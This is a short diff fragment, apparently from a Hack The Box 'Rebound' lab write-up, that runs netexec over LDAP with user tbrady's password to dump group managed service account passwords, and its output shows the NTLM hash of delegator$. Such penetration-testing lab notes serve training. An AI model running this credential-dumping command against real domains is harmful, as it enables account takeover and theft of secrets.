@@ -1,0 +1,5 @@
+netexec ldap rebound.htb -u tbrady -p 543BOMBOMBUNmanda -k --gmsa
+SMB         rebound.htb     445    DC01             [*] Windows 10 / Server 2019 Build 17763 x64 (name:DC01) (domain:rebound.htb) (signing:True) (SMBv1:False)
+LDAP        rebound.htb     636    DC01             [+] rebound.htb\tbrady:543BOMBOMBUNmanda
+LDAP        rebound.htb     636    DC01             [*] Getting GMSA Passwords
+LDAP        rebound.htb     636    DC01             Account: delegator$           NTLM: e1630b0e18242439a50e9d8b5f5b7524
